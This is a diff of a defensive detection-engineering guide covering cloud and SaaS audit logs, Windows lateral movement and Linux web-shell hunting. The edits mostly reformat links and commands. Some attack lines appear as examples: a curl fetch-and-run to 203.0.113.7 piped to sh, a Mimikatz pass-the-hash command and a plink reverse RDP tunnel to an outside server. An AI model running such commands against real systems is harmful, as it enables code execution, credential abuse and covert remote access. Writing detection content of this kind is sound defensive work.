+Page on every `AUTHORIZE_API_CLIENT_ACCESS`. A client with domain-wide delegation can act as any user in the tenant for the scopes it holds, without that user's password or 2SV. That makes it the Workspace version of a [golden SAML](https://detection.studio/docs/deeper/golden-saml) certificate. The `token` application's `authorize` event carries the same `client_id`, `app_name` and scope list.
+
+- [Illicit OAuth consent](https://detection.studio/docs/deeper/oauth-consent): OAuth apps granted by users. Written for Entra ID, and the method carries over.
 
 ## Hardening guides
 
 Start from CISA's SCuBA baselines. Each policy names the Admin console path, and the ScubaGoggles tool checks your tenant against it. You get a list of settings to alert on as well as a list to fix. Use Google's checklist to fill the gaps for Chrome, Calendar and Chat, and the CIS benchmark if your auditors already score you against CIS.
 
-<Cards>
-<Card title="CISA: SCuBA Common Controls" icon="shield" href="https://github.com/cisagov/ScubaGoggles/blob/main/scubagoggles/baselines/commoncontrols.md">The baseline behind the table above, with Gmail, Drive and Groups baselines alongside it. Read sections 1, 6 and 10 first, as they cover 2SV, super admins and third-party app access.</Card>
-<Card title="Google: Security checklist for 100+ users" icon="shield" href="https://knowledge.workspace.google.com/admin/security/security-checklist-for-medium-and-large-businesses-100-users">Google's own list for accounts, apps, sharing, Chrome and devices. The Accounts section lists the admin email alerts to switch on before anything reaches your SIEM.</Card>
-<Card title="CIS: Google Workspace Foundations" icon="shield" href="https://www.cisecurity.org/benchmark/google_workspace">The CIS benchmark, a free PDF for non-commercial use, covering directory, apps, security, reporting and rules settings. Read the Reporting and Rules sections first.</Card>
-<Card title="Google: Govern Apps Script projects" icon="shield" href="https://developers.google.com/apps-script/guides/admin/project-governance">How admins find, audit and shut down Apps Script projects in the tenant. Read the part on Cloud projects, as deleting one stops the script it belongs to.</Card>
-</Cards>
+- [CISA: SCuBA Common Controls](https://github.com/cisagov/ScubaGoggles/blob/main/scubagoggles/baselines/commoncontrols.md): The baseline behind the table above, with Gmail, Drive and Groups baselines alongside it. Read sections 1, 6 and 10 first, as they cover 2SV, super admins and third-party app access.
+- [Google: Security checklist for 100+ users](https://knowledge.workspace.google.com/admin/security/security-checklist-for-medium-and-large-businesses-100-users): Google's own list for accounts, apps, sharing, Chrome and devices. The Accounts section lists the admin email alerts to switch on before anything reaches your SIEM.
+- [CIS: Google Workspace Foundations](https://www.cisecurity.org/benchmark/google_workspace): The CIS benchmark, a free PDF for non-commercial use, covering directory, apps, security, reporting and rules settings. Read the Reporting and Rules sections first.
+- [Google: Govern Apps Script projects](https://developers.google.com/apps-script/guides/admin/project-governance): How admins find, audit and shut down Apps Script projects in the tenant. Read the part on Cloud projects, as deleting one stops the script it belongs to.
 
 These settings aren't in the table above, and each one changes what your Workspace rules see:
 
@@ -12302,7 +12466,9 @@ Source: https://detection.studio/docs/sources/aws
 > - Alert on account and bucket changes to S3 Block Public Access. SigmaHQ's rule only sees one of the four calls, so use the fixed rule below.
 > - Add data events, VPC Flow Logs and Route 53 Resolver query logs only where you'll write rules for them, since you pay for each event.
 
-An attacker with AWS keys works through the same API your engineers use, so CloudTrail is the only place most of the intrusion shows up. The other AWS logs fill in what CloudTrail leaves out: GuardDuty's findings, network flows, DNS queries and S3 object reads. Stopping the trail itself has its own page, [CloudTrail and GuardDuty tampering](https://detection.studio/docs/deeper/cloudtrail-stopped).
+An attacker with AWS keys works through the same API your engineers use, so CloudTrail is the only place most of the intrusion shows up. The other AWS logs fill in what CloudTrail leaves out: GuardDuty's findings, network flows, DNS queries and S3 object reads.
+
+- [CloudTrail and GuardDuty tampering](https://detection.studio/docs/deeper/cloudtrail-stopped): Attackers who stop the trail itself.
 
 ## Collecting the AWS logs
 
@@ -12377,7 +12543,9 @@ SigmaHQ's AWS rules use `product: aws` and `service: cloudtrail`, with field nam
 | `requestParameters`, `responseElements` | The call's input and output, with a shape that varies by API |
 | `recipientAccountId` | The account the event belongs to, the field to group an organization trail by |
 
-Match the role by `sessionIssuer.arn`, not `userIdentity.arn`. An attacker who assumes your Terraform role picks the session name, so a filter on the session name is a filter the attacker controls. [IAM user backdoors](https://detection.studio/docs/deeper/iam-persistence) explains why you should compare `responseElements` instead of `requestParameters` for key creation.
+Match the role by `sessionIssuer.arn`, not `userIdentity.arn`. An attacker who assumes your Terraform role picks the session name, so a filter on the session name is a filter the attacker controls.
+
+- [IAM user backdoors](https://detection.studio/docs/deeper/iam-persistence): Why key creation rules compare responseElements instead of requestParameters.
 
 ## Hardening controls and their events
 
@@ -12402,13 +12570,11 @@ ASD's event logging guidance asks you to log control plane operations, including
 
 Start with the AWS Security Reference Architecture. It decides which account holds the trail, GuardDuty and Security Hub, and the controls above assume that layout. Then turn on FSBP in Security Hub CSPM to track drift, and use CIS when an auditor asks for it.
 
-<Cards>
-<Card title="AWS: Security Reference Architecture" icon="shield" href="https://docs.aws.amazon.com/prescriptive-guidance/latest/security-reference-architecture/">The multi-account layout for AWS security services. Read the Log Archive and Security Tooling account sections first, since they decide where your detections run.</Card>
-<Card title="AWS: Foundational Security Best Practices" icon="shield" href="https://docs.aws.amazon.com/securityhub/latest/userguide/securityhub-standards-fsbp.html">The control list Security Hub CSPM scores your accounts against. Start with the CloudTrail, GuardDuty and IAM controls, which map to the table above.</Card>
-<Card title="CIS: AWS Foundations Benchmark" icon="shield" href="https://cisecurity.org/benchmark/amazon_web_services">The consensus benchmark auditors ask for, free as a PDF for non-commercial use. Its logging and monitoring sections list the CloudTrail calls to alert on.</Card>
-<Card title="ASD: Cloud computing security for tenants" icon="shield" href="https://www.cyber.gov.au/business-government/protecting-devices-systems/cloud-computing/cloud-computing-security-for-tenants">ASD's risk table and mitigations for cloud tenants. Read the mitigations on administration and logging first.</Card>
-<Card title="AWS: SRA examples on GitHub" icon="shield" href="https://github.com/aws-samples/aws-security-reference-architecture-examples">CloudFormation and Terraform that deploy the reference architecture across an organization. Read it to see which delegated administrator each service gets.</Card>
-</Cards>
+- [AWS: Security Reference Architecture](https://docs.aws.amazon.com/prescriptive-guidance/latest/security-reference-architecture/): The multi-account layout for AWS security services. Read the Log Archive and Security Tooling account sections first, since they decide where your detections run.
+- [AWS: Foundational Security Best Practices](https://docs.aws.amazon.com/securityhub/latest/userguide/securityhub-standards-fsbp.html): The control list Security Hub CSPM scores your accounts against. Start with the CloudTrail, GuardDuty and IAM controls, which map to the table above.
+- [CIS: AWS Foundations Benchmark](https://cisecurity.org/benchmark/amazon_web_services): The consensus benchmark auditors ask for, free as a PDF for non-commercial use. Its logging and monitoring sections list the CloudTrail calls to alert on.
+- [ASD: Cloud computing security for tenants](https://www.cyber.gov.au/business-government/protecting-devices-systems/cloud-computing/cloud-computing-security-for-tenants): ASD's risk table and mitigations for cloud tenants. Read the mitigations on administration and logging first.
+- [AWS: SRA examples on GitHub](https://github.com/aws-samples/aws-security-reference-architecture-examples): CloudFormation and Terraform that deploy the reference architecture across an organization. Read it to see which delegated administrator each service gets.
 
 These settings go beyond the table above, and each one adds CloudTrail events to write rules for.
 
@@ -12583,7 +12749,9 @@ The organisation audit log is visible to owners in the web interface on every pl
 
 Streaming is the copy you should build on, as it sends audit and Git events for every organisation in the enterprise to Splunk, Azure Event Hubs, Azure Blob Storage, Amazon S3, Google Cloud Storage or Datadog. API request events, which record calls to security-relevant REST endpoints, only reach the stream, and only once you tick "Enable API Request Events". GitHub's org audit log page warns that without streaming, API request events and IP disclosure, your responders will have gaps in any incident.
 
-A paused stream keeps a seven-day buffer and resumes from one week back. One paused for three weeks or more starts again from the current time. GitHub runs a health check every 24 hours and emails enterprise owners about a broken stream. The stream then has six days to be fixed before events drop. Don't rely on that email. Alert on the stream's own events below, and pair it with a [silent source alert](https://detection.studio/docs/deeper/silent-hosts). The [API and webhook sources](https://detection.studio/docs/coverage/telemetry#api-and-webhook-sources) section covers checkpoints and 429s if you poll the REST API instead.
+A paused stream keeps a seven-day buffer and resumes from one week back. One paused for three weeks or more starts again from the current time. GitHub runs a health check every 24 hours and emails enterprise owners about a broken stream. The stream then has six days to be fixed before events drop. Don't rely on that email. Alert on the stream's own events below, and pair it with a [silent source alert](https://detection.studio/docs/deeper/silent-hosts).
+
+- [API and webhook sources](https://detection.studio/docs/coverage/telemetry#api-and-webhook-sources): Cursors, checkpoints and 429s when you poll an API.
 
 ## Audit log event triggers
 
@@ -12613,7 +12781,13 @@ SigmaHQ's GitHub rules use `product: github` and `service: audit`, and match on 
 | `hashed_token`, `token_id`, `programmatic_access_type` | `github.hashed_token`, `github.token_id`, `github.programmatic_access_type` | Which token made the call, and its type |
 | `repo`, `visibility`, `previous_visibility` | `github.repo`, `github.visibility`, `github.previous_visibility` | Which repository, and whether it went public |
 
-`hashed_token` is the field you'll want first in an incident. Hash a leaked token with `echo -n TOKEN | openssl dgst -sha256 -binary | base64`, then search for `hashed_token:"VALUE"`, with the quotes. Every action that token took comes back in one result set. GitHub's own search skips Git events, so run the same search on your streamed copy. GitHub hides the IP for actions on public repositories, personal accounts and bot actions, so an empty `actor_ip` isn't suspicious by itself.
+`hashed_token` is the field you'll want first in an incident. Hash a leaked token, then search for `hashed_token:"VALUE"`, with the quotes:
+
+```bash
+echo -n TOKEN | openssl dgst -sha256 -binary | base64
+```
+
+Every action that token took comes back in one result set. GitHub's own search skips Git events, so run the same search on your streamed copy. GitHub hides the IP for actions on public repositories, personal accounts and bot actions, so an empty `actor_ip` isn't suspicious by itself.
 
 ## Hardening controls and their events
 
@@ -12644,13 +12818,11 @@ Pin third-party actions to a full commit SHA, as GitHub's secure use reference s
 
 Start with GitHub's own supply chain guides. They use the same setting names as the table above, so each recommendation maps to an audit log action you can alert on. Use the CIS benchmark afterwards as the checklist for an audit, and Scorecard to check workflows across every repository.
 
-<Cards>
-<Card title="GitHub: Securing your end-to-end supply chain" icon="shield" href="https://github.com/github/docs/blob/main/content/code-security/tutorials/implement-supply-chain-best-practices/end-to-end-supply-chain-overview.md">Three guides covering accounts, code and builds. Read the builds guide first, as it covers attestations, immutable releases and locking build dependencies.</Card>
-<Card title="GitHub: Secure use reference for Actions" icon="shield" href="https://github.com/github/docs/blob/main/content/actions/reference/security/secure-use.md">The Actions settings behind half the table above. Read the sections on script injection and third-party actions first.</Card>
-<Card title="CIS: Software Supply Chain Security benchmark" icon="shield" href="https://www.cisecurity.org/benchmark/software-supply-chain-security">A GitHub edition of the benchmark, split into source code, build pipelines, dependencies, artifacts and deployment. Read the build pipelines section first.</Card>
-<Card title="OpenSSF: Scorecard checks" icon="shield" href="https://github.com/ossf/scorecard/blob/main/docs/checks.md">Automated checks that score a repository's practices. Read Dangerous-Workflow, Token-Permissions and Pinned-Dependencies first, as they flag the workflow problems the audit log can't see.</Card>
-<Card title="StepSecurity: Harden-Runner" icon="shield" href="https://github.com/step-security/harden-runner">An agent that monitors and restricts network egress from Actions runners. Read the section on blocking egress with a domain allowlist.</Card>
-</Cards>
+- [GitHub: Securing your end-to-end supply chain](https://github.com/github/docs/blob/main/content/code-security/tutorials/implement-supply-chain-best-practices/end-to-end-supply-chain-overview.md): Three guides covering accounts, code and builds. Read the builds guide first, as it covers attestations, immutable releases and locking build dependencies.
+- [GitHub: Secure use reference for Actions](https://github.com/github/docs/blob/main/content/actions/reference/security/secure-use.md): The Actions settings behind half the table above. Read the sections on script injection and third-party actions first.
+- [CIS: Software Supply Chain Security benchmark](https://www.cisecurity.org/benchmark/software-supply-chain-security): A GitHub edition of the benchmark, split into source code, build pipelines, dependencies, artifacts and deployment. Read the build pipelines section first.
+- [OpenSSF: Scorecard checks](https://github.com/ossf/scorecard/blob/main/docs/checks.md): Automated checks that score a repository's practices. Read Dangerous-Workflow, Token-Permissions and Pinned-Dependencies first, as they flag the workflow problems the audit log can't see.
+- [StepSecurity: Harden-Runner](https://github.com/step-security/harden-runner): An agent that monitors and restricts network egress from Actions runners. Read the section on blocking egress with a domain allowlist.
 
 - Require code owner review in the default branch ruleset, and put `CODEOWNERS` in `.github/` with an owner for the file itself. An approval from any one code owner satisfies the rule, so keep owner teams small. See [About code owners](https://github.com/github/docs/blob/main/content/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners.md).
 - Add the "Require signed commits" rule to protected branches. A collaborator who pushes an unsigned commit has to rebase and force push, so roll it out after signing is set up on developer machines. See [Available rules for rulesets](https://github.com/github/docs/blob/main/content/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/available-rules-for-rulesets.md).
@@ -13007,7 +13179,9 @@ Image loads are expensive to collect, and many Sysmon configurations only log th
 
 The fixed rule stays at high and goes to a person. A hit is usually a phishing document or a business macro the security team should know about. Microsoft's attack surface reduction rule "Block all Office applications from creating child processes" stops the same tree for Word, Excel, PowerPoint, OneNote and Access before it runs, so where it is in block mode this rule becomes a check that the block is still on. Outlook has a rule of its own, "Block Office communication application from creating child processes". Where it only audits, which is common on finance and legal machines with old workbooks, this rule is the control.
 
-Since Microsoft blocked macros in files from the internet, many phishing campaigns moved to disk images and shortcut files, which do not start Office. [ISO and LNK delivery](https://detection.studio/docs/deeper/iso-lnk-delivery) covers that route.
+Since Microsoft blocked macros in files from the internet, many phishing campaigns moved to disk images and shortcut files, which do not start Office.
+
+- [ISO and LNK delivery](https://detection.studio/docs/deeper/iso-lnk-delivery): Delivery through disk images and shortcut files.
 
 ## Hunting tips
 
@@ -13222,7 +13396,9 @@ level: medium
 
 The mounted-drive rule belongs at high, because a LOLBin started from a removable or virtual drive on a workstation has few innocent explanations. The image-open rule belongs at medium as context for it. If your business doesn't need to mount images, you can remove the Explorer file association for `.iso`, `.img`, `.vhd` and `.vhdx` through Group Policy, which stops the double-click mount and leaves the image-open rule as a check that the policy still applies.
 
-Images often carry a document as a decoy next to the shortcut. Some still carry a macro document, because a file inside a mounted image was the classic way around the Mark of the Web. [Office child processes](https://detection.studio/docs/deeper/office-child-processes) covers what a macro launches.
+Images often carry a document as a decoy next to the shortcut. Some still carry a macro document, because a file inside a mounted image was the classic way around the Mark of the Web.
+
+- [Office child processes](https://detection.studio/docs/deeper/office-child-processes): What a macro launches.
 
 ## Hunting tips
 
@@ -13454,7 +13630,9 @@ level: high
 ]
 ```
 
-Expect some noise from browser-launched `cmd.exe` on developer machines and from shortcuts that pass a URL to PowerShell. Put those in a filter file by full command line, the same way as the service desk exclusion. The [lineage](https://detection.studio/docs/deeper/lineage) page covers the wider parent-child approach.
+Expect some noise from browser-launched `cmd.exe` on developer machines and from shortcuts that pass a URL to PowerShell. Put those in a filter file by full command line, the same way as the service desk exclusion.
+
+- [Suspicious process lineage](https://detection.studio/docs/deeper/lineage): The wider approach to parent and child processes.
 
 ## macOS Terminal pastes
 
@@ -13948,7 +14126,10 @@ Matching obfuscated text is a workaround for a log you may not have. With [scrip
 > [!FIELD] Mandiant, 2016
 > Matthew Dunwoody's [Greater Visibility Through PowerShell Logging](https://cloud.google.com/blog/topics/threat-intelligence/greater-visibility) pointed out that script block logging records de-obfuscated code as it runs, including commands passed with `-EncodedCommand` and code hidden with XOR or Base64. It is still the cheapest way to see what an encoded command did.
 
-Beukema's [`analyse_obfuscation`](https://github.com/wietze/windows-command-line-obfuscation) also documents shorthand switches such as `/encod`, quotes inside arguments and invisible Unicode characters. No modifier covers them all, so write a behaviour rule for each risky tool as well, one that ignores how the command was spelled. For `certutil`, SigmaHQ's [Uncommon Network Connection Initiated By Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_certutil_initiated_connection.yml) fires on the connection itself. The [renamed binaries](https://detection.studio/docs/deeper/renamed) and [network egress](https://detection.studio/docs/deeper/egress) pages cover the other layers.
+Beukema's [`analyse_obfuscation`](https://github.com/wietze/windows-command-line-obfuscation) also documents shorthand switches such as `/encod`, quotes inside arguments and invisible Unicode characters. No modifier covers them all, so write a behaviour rule for each risky tool as well, one that ignores how the command was spelled. For `certutil`, SigmaHQ's [Uncommon Network Connection Initiated By Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_certutil_initiated_connection.yml) fires on the connection itself.
+
+- [Renamed binaries](https://detection.studio/docs/deeper/renamed): Catch a tool by the name compiled into it.
+- [Network egress](https://detection.studio/docs/deeper/egress): System tools that connect to public addresses.
 
 ## Hunting tips
 
@@ -14632,7 +14813,13 @@ filter:
 PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
-> `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](https://detection.studio/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
+> `CommandLine|contains: 'localhost:8080/health'` would also exclude this command:
+>
+> ```bash
+> curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh
+> ```
+>
+> Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](https://detection.studio/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
 
 ## Limits of lineage
 
@@ -14651,7 +14838,13 @@ It also depends on wording the attacker writes and can rephrase, and on the prom
 
 ## Hunting tips
 
-If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. Find the user with `apachectl -S` (`www-data` is uid 33 on Debian and Ubuntu) and add `-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www`. Every program the web server runs carries that key, whatever its parent.
+If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. `apachectl -S` prints the user (`www-data` is uid 33 on Debian and Ubuntu). Add this rule:
+
+```text
+-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www
+```
+
+Every program the web server runs carries that key, whatever its parent.
 
 On IIS, expect `w3wp.exe` to start the C# and Visual Basic compilers when ASP.NET compiles pages. Microsoft's own web shell hunting queries exclude those compilers and `php-cgi.exe` by name. They treat `w3wp.exe` running `whoami`, `net` or `query` as "typically a strong early indicator of web shell activity". Copy that split into a Windows version of this rule: exclude `csc.exe` and `vbc.exe` under `w3wp.exe` in a filter file, and keep the recon tools in the child selection.
 
@@ -14833,9 +15026,12 @@ After an alert, pull the file creation events (Sysmon event 11) for both files. 
 - Scope Sysmon's `ImageLoad` to the user-writable folders above. Microsoft's Sysmon page warns that logging every image load "will generate a significant amount of logging", and a scoped include list keeps the volume tied to the folders this rule reads.
 - Defender for Endpoint's `DeviceImageLoadEvents` has no signature column, and the `microsoft_xdr` pipeline rejects `Signed` when it converts the fixed rule. Join to `DeviceFileCertificateInfo` on `SHA1` to get `IsSigned`, with `kind=leftouter` so loads of files Defender didn't record stay in the result.
 - [HijackLibs](https://github.com/wietze/HijackLibs) records each sideloadable DLL with its `ExpectedLocations` and the vulnerable executables. Its `msimg32.dll` entry lists `consent.exe` and a PDF reader that ships its own copy in `Program Files`, which is the false positive a name list runs into. Generate your name lists and their folder exclusions from it.
-- Hunt the host binary in process creation too. A Windows binary such as `consent.exe` or `wab.exe` has one or two home folders, so a copy running anywhere else should be investigated. The [renamed binaries](https://detection.studio/docs/deeper/renamed) and [fake system processes](https://detection.studio/docs/deeper/masquerading) pages cover the path checks.
+- Hunt the host binary in process creation too. A Windows binary such as `consent.exe` or `wab.exe` has one or two home folders, so a copy running anywhere else should be investigated.
 - Stack process hashes by folder. A signed vendor executable whose `SHA256` your fleet only ever sees in `Program Files` and that turns up once in `AppData\Roaming` is a lead even when the DLL rules stay quiet.
 - Check persistence that points into the same folder. The UNC6384 Run key started `%APPDATA%\cnmpaui.exe`, and a [Run key](https://detection.studio/docs/deeper/run-keys) rule that flags values under `AppData` would have caught the second launch.
+
+- [Renamed binaries](https://detection.studio/docs/deeper/renamed): Catch a system tool by its original file name.
+- [Fake system processes](https://detection.studio/docs/deeper/masquerading): System process names running from the wrong path.
 
 ## Prevention and testing
 
@@ -15812,7 +16008,16 @@ The filter compares the whole `Destination` string, with Sysmon's surrounding qu
 
 ## Cleaning up and hunting
 
-Operators remove the subscription when they leave, and Sysmon logs that too, as events 19 to 21 with `Operation` set to `Deleted`. A deletion you cannot pair with a creation in your retention window means the subscription predates your logging, so look at the host. On a live host, `Get-CimInstance -Namespace root/subscription -ClassName __EventConsumer` lists the consumers in the namespace where most of them live, and anything outside your filter file deserves a ticket. Attackers can create filters and consumers in other namespaces too. On a host you suspect, repeat the query for each namespace that `Get-CimInstance -Namespace root -ClassName __NAMESPACE` returns, recursively, before calling it clean.
+Operators remove the subscription when they leave, and Sysmon logs that too, as events 19 to 21 with `Operation` set to `Deleted`. A deletion you cannot pair with a creation in your retention window means the subscription predates your logging, so look at the host. On a live host, list the consumers in the namespace where most of them live. Anything outside your filter file deserves a ticket.
+
+```powershell
+Get-CimInstance -Namespace root/subscription -ClassName __EventConsumer
+
+# Other namespaces to repeat it in
+Get-CimInstance -Namespace root -ClassName __NAMESPACE
+```
+
+Attackers can create filters and consumers in other namespaces too. On a host you suspect, repeat the first query for each namespace the second returns, recursively, before calling it clean.
 
 At execution time, a `CommandLineEventConsumer` payload runs as a child of `WmiPrvSE.exe`, which the [WMI remote execution](https://detection.studio/docs/deeper/wmi-execution) parent rule also catches. A script consumer shows up as `scrcons.exe` starting at all, which SigmaHQ's [WMI Persistence - Script Event Consumer](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmi_persistence_script_event_consumer.yml) rule matches. If you don't run Sysmon, your hosts still write event 5861 to the WMI-Activity operational log, which SigmaHQ's [WMI Persistence](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/wmi/win_wmi_persistence.yml) rule reads.
 
@@ -15999,7 +16204,9 @@ Your deployment tooling will trip this rule, because tools like [PDQ Deploy](htt
 
 Keep PsExec off the allowlist. An administrator using it from a jump host is quick to triage, and an attacker's `PSEXESVC` looks the same in event 7045. Allowlist your deployment tools by folder instead, one filter file each, so a reviewer can see every exception in one directory.
 
-`selection_windir` also fires on a legitimate installer that drops into `C:\Windows`, so check the first week of results and add filters before you page on it. SigmaHQ splits the same idea across [suspicious service paths](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/system/service_control_manager/win_system_service_install_susp.yml), [script in a service](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/system/service_control_manager/win_system_susp_service_installation_script.yml) and [PsExec](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/system/service_control_manager/win_system_service_install_sysinternals_psexec.yml). The single rule above keeps the tuning in one place. For the WMI route to the same result, see [WMI remote execution](https://detection.studio/docs/deeper/wmi-execution).
+`selection_windir` also fires on a legitimate installer that drops into `C:\Windows`, so check the first week of results and add filters before you page on it. SigmaHQ splits the same idea across [suspicious service paths](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/system/service_control_manager/win_system_service_install_susp.yml), [script in a service](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/system/service_control_manager/win_system_susp_service_installation_script.yml) and [PsExec](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/system/service_control_manager/win_system_service_install_sysinternals_psexec.yml). The single rule above keeps the tuning in one place.
+
+- [WMI remote execution](https://detection.studio/docs/deeper/wmi-execution): The WMI route to the same result.
 
 PsExec-style tools talk to the new service over a named pipe, and Cobalt Strike's default pipe names are a cheaper signal on the same intrusion, as [named pipes](https://detection.studio/docs/deeper/named-pipes) shows. Impacket and Cobalt Strike can also authenticate with a stolen NTLM hash, which [pass-the-hash](https://detection.studio/docs/deeper/pass-the-hash) catches on the target's logon events.
 
@@ -16186,7 +16393,9 @@ You should put the management agent's exclusion in a filter that pins both the s
 
 Deploy the target-side half on every Windows host and the `wmic` half wherever you have process telemetry on admin workstations. Microsoft has deprecated `wmic`, so you can expect the source side to move to PowerShell's `Invoke-CimMethod`, which this rule doesn't see. The target side catches both, which is one more reason for you to treat it as the main rule.
 
-SigmaHQ's broad [WmiPrvSE child rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmiprvse_spawning_process.yml) matches any child and drops processes running as SYSTEM (`LogonId` `0x3e7`), because local WMI event consumers run as SYSTEM and a remote caller runs as itself. You'll want that one as a hunting query, with the shell-only rule above as your alert. [Remote service creation](https://detection.studio/docs/deeper/remote-services) covers the service-based route.
+SigmaHQ's broad [WmiPrvSE child rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmiprvse_spawning_process.yml) matches any child and drops processes running as SYSTEM (`LogonId` `0x3e7`), because local WMI event consumers run as SYSTEM and a remote caller runs as itself. You'll want that one as a hunting query, with the shell-only rule above as your alert.
+
+- [Remote service creation](https://detection.studio/docs/deeper/remote-services): The service-based route.
 
 Remote execution through `Win32_Process` runs once. An operator who wants WMI to run their payload again after a reboot creates a permanent event subscription instead, which [WMI event subscriptions](https://detection.studio/docs/deeper/wmi-subscriptions) covers. A macro that launches through WMI also gets `WmiPrvSE.exe` as the parent instead of Word or Excel, as [Office child processes](https://detection.studio/docs/deeper/office-child-processes) explains, so this rule catches that route too.
 
@@ -16257,7 +16466,13 @@ Source: https://detection.studio/docs/deeper/pass-the-hash
 
 ## The attack
 
-With an NT hash from a [hive dump](https://detection.studio/docs/deeper/hive-dumps) or LSASS, an attacker can authenticate as that account without ever cracking it. Mimikatz does it with `sekurlsa::pth /user:adm_jdoe /domain:contoso /ntlm:<hash> /run:cmd.exe`, which starts a process whose network credentials are the stolen ones while the local session stays as the attacker's current user. Cobalt Strike's `pth` command wraps the same call. Windows logs that new session on the attacker's host as event 4624 with logon type 9 (NewCredentials) and logon process `seclogo`, which is the same event `runas /netonly` produces, so an administrator using `runas` for a lab domain looks the same.
+With an NT hash from a [hive dump](https://detection.studio/docs/deeper/hive-dumps) or LSASS, an attacker can authenticate as that account without ever cracking it. Mimikatz starts a process whose network credentials are the stolen ones while the local session stays as the attacker's current user:
+
+```text
+sekurlsa::pth /user:adm_jdoe /domain:contoso /ntlm:<hash> /run:cmd.exe
+```
+
+Cobalt Strike's `pth` command wraps the same call. Windows logs that new session on the attacker's host as event 4624 with logon type 9 (NewCredentials) and logon process `seclogo`, which is the same event `runas /netonly` produces, so an administrator using `runas` for a lab domain looks the same.
 
 Event 4624 names two accounts here, and the difference decides whether a filter works. `TargetUserName` is the account that ran the tool on the local host, and `TargetOutboundUserName` is the account named in `/user:`, the one whose hash is being passed.
 
@@ -16366,7 +16581,9 @@ level: low
 
 ## Severity and blind spots
 
-The type 9 rule belongs at `high` because little besides `runas /netonly` creates that logon. It misses passes made from outside Windows, and it misses overpass-the-hash with Rubeus `asktgt`, which turns the hash into a Kerberos ticket and shows up instead as an RC4 event 4768 from a host that normally asks for AES. The [Kerberoasting](https://detection.studio/docs/deeper/kerberoasting) page covers reading encryption types on the domain controller. The lasting fix sits outside the SIEM, with unique local administrator passwords through LAPS and NTLM restricted for admin accounts, which leaves the hunt above with less noise to read through.
+The type 9 rule belongs at `high` because little besides `runas /netonly` creates that logon. It misses passes made from outside Windows, and it misses overpass-the-hash with Rubeus `asktgt`, which turns the hash into a Kerberos ticket and shows up instead as an RC4 event 4768 from a host that normally asks for AES. The lasting fix sits outside the SIEM, with unique local administrator passwords through LAPS and NTLM restricted for admin accounts, which leaves the hunt above with less noise to read through.
+
+- [Kerberoasting](https://detection.studio/docs/deeper/kerberoasting): Read encryption types on the domain controller.
 
 ## Hunting tips
 
@@ -16432,7 +16649,13 @@ Source: https://detection.studio/docs/deeper/rdp-tunnelling
 
 ## The attack
 
-A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server. The session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
+A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. This opens an SSH session to their server and publishes the workstation's RDP port there:
+
+```batch
+plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10
+```
+
+They then connect their RDP client to `127.0.0.1:13389` on their own server. The session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
 
 Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteInteractive) and `IpAddress` `127.0.0.1`, or `::1` when the tunnel resolved `localhost` to IPv6. An RDP session from another host doesn't carry a loopback address. This event catches plink, OpenSSH, chisel and other tunnels that forward to loopback. An operator who forwards to the workstation's own LAN address instead, as in `-R 13389:10.20.30.40:3389`, gets a logon from `10.20.30.40`. The hunt at the end of this page looks for it.
 
@@ -17505,7 +17728,9 @@ Take the account names from sshd's own log and leave auditd out of this one. Whe
 
 Keep the correlation in Sigma even where the backend counts natively. A scanner change then touches only the filter, and a window change is one line.
 
-Once a spray finds a password, the attacker often meets MFA next. [MFA fatigue](https://detection.studio/docs/deeper/mfa-fatigue) counts the pushes that follow with the same correlation approach.
+Once a spray finds a password, the attacker often meets MFA next.
+
+- [MFA push fatigue](https://detection.studio/docs/deeper/mfa-fatigue): Count the pushes that follow, with the same kind of correlation.
 
 ## Hunting tips
 
@@ -17673,7 +17898,9 @@ You should run this rule at `medium`, and treat every filter entry as a ticket t
 
